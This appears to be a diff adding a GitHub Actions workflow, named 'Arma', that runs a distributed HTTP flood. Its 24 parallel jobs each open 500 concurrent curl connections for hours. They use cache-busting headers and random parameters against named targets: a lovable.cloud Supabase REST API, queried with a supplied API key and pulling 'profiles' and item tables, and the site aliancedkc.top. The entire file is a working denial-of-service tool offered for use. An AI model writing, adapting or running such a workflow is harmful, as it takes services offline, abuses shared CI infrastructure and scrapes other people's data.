@@ -1,0 +1,111 @@
+name: Arma
+on:
+  workflow_dispatch:
+    inputs:
+      alvos:
+        description: "URLs, uma por linha. Use {o}=offset e {r}=aleatorio"
+        default: |
+          https://c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud/rest/v1/items?select=*&limit=1000&order=clicks.desc&offset={o}
+          https://c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud/rest/v1/items?select=*&limit=1000&order=created_at.desc&offset={o}
+          https://c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud/rest/v1/items?select=*&limit=1000&order=name.asc&offset={o}
+          https://c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud/rest/v1/items?select=*&limit=1000&order=vip.desc&offset={o}
+          https://c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud/rest/v1/items?select=*&limit=1000&order=updated_at.desc&offset={o}
+          https://c--f35cd1e5-8823-49dd-ad13-20b38f307a4c-prod.lovable.cloud/rest/v1/profiles?select=*
+          https://aliancedkc.top/
+          https://aliancedkc.top/comunidades
+          https://aliancedkc.top/equipe
+      headers:
+        description: "headers extras, um por linha (Name: value)"
+        default: "apikey: sb_publishable_t3EAzLxHedajoHdSXWxQWw_SBmxYwgS"
+      metodo:
+        description: "GET ou POST"
+        default: "GET"
+      corpo:
+        description: "corpo do POST (vazio no GET)"
+        default: ""
+      concorrencia:
+        description: "conexoes por shard"
+        default: "500"
+      comprimir:
+        description: "sim = --compressed"
+        default: "nao"
+      minutos:
+        description: "duracao em minutos"
+        default: "340"
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        onda: [1,2]
+        shard: [1,2,3,4,5,6,7,8,9,10,11,12]
+    steps:
+      - name: montar
+        env:
+          ALVOS: ${{ inputs.alvos }}
+          HEADERS: ${{ inputs.headers }}
+          CONC: ${{ inputs.concorrencia }}
+          SHARD: ${{ matrix.shard }}
+        run: |
+          set -u
+          : > c.cfg
+          while IFS= read -r h; do
+            [ -n "$h" ] && echo "header = \"$h\"" >> c.cfg
+          done <<< "$HEADERS"
+          echo 'header = "Cache-Control: no-cache"' >> c.cfg
+          echo 'header = "Pragma: no-cache"' >> c.cfg
+          echo 'header = "Prefer: count=exact"' >> c.cfg
+          mapfile -t A <<< "$(printf '%s' "$ALVOS" | sed '/^[[:space:]]*$/d')"
+          n=${#A[@]}
+          echo "alvos=$n"
+          for i in $(seq 0 $((CONC - 1))); do
+            raw="${A[$(( (i + SHARD * 3) % n ))]}"
+            hasph=0
+            case "$raw" in *"{o}"*|*"{r}"*) hasph=1;; esac
+            o=$(( (i * 7 + SHARD * 13) % 126 ))
+            r=$(( RANDOM * 32768 + RANDOM ))
+            u="${raw//\{o\}/$o}"
+            u="${u//\{r\}/$r}"
+            if [ $hasph -eq 0 ]; then
+              case "$u" in *"?"*) u="$u&_r=$r";; *) u="$u?_r=$r";; esac
+            fi
+            echo "url = \"$u\"" >> c.cfg
+          done
+          echo "urls=$(grep -c '^url' c.cfg)"
+          printf '%s' "${{ inputs.corpo }}" > body.txt
+      - name: preflight
+        run: |
+          U=$(grep -m1 '^url' c.cfg | sed 's/^url = "//; s/"$//')
+          echo "alvo: $U"
+          A=(-s -o /dev/null -w 'preflight=%{http_code} bytes=%{size_download}\n' --max-time 30)
+          [ -s body.txt ] && A+=(-X POST -d @body.txt)
+          curl "${A[@]}" --url "$U" || true
+      - name: flood
+        env:
+          MIN: ${{ inputs.minutos }}
+          COMP: ${{ inputs.comprimir }}
+          SHARD: ${{ matrix.shard }}
+          ONDA: ${{ matrix.onda }}
+        run: |
+          set -u
+          EXTRA=()
+          [ -s body.txt ] && EXTRA=(-X POST -d @body.txt)
+          [ "$COMP" = "sim" ] && EXTRA+=(--compressed)
+          : > out.log
+          end=$((SECONDS + MIN * 60))
+          n=0
+          while [ $SECONDS -lt $end ]; do
+            n=$((n+1))
+            curl -s -K c.cfg -Z --parallel-max 500 --http2 --max-time 40 \
+              "${EXTRA[@]}" -o /dev/null \
+              -w '%{http_code} %{size_download}\n' >> out.log
+            echo "onda=$ONDA shard=$SHARD lote=$n req=$(wc -l < out.log) mb=$(awk '{s+=$2}END{printf "%.0f",s/1048576}' out.log)"
+            sleep 0.$(( RANDOM % 9 ))
+          done
+      - name: resumo
+        if: always()
+        run: |
+          awk '{c[$1]++; s+=$2} END{for(k in c) printf "%s %d\n", k, c[k]; printf "MB %.0f\n", s/1048576}' out.log | tee -a "$GITHUB_STEP_SUMMARY"
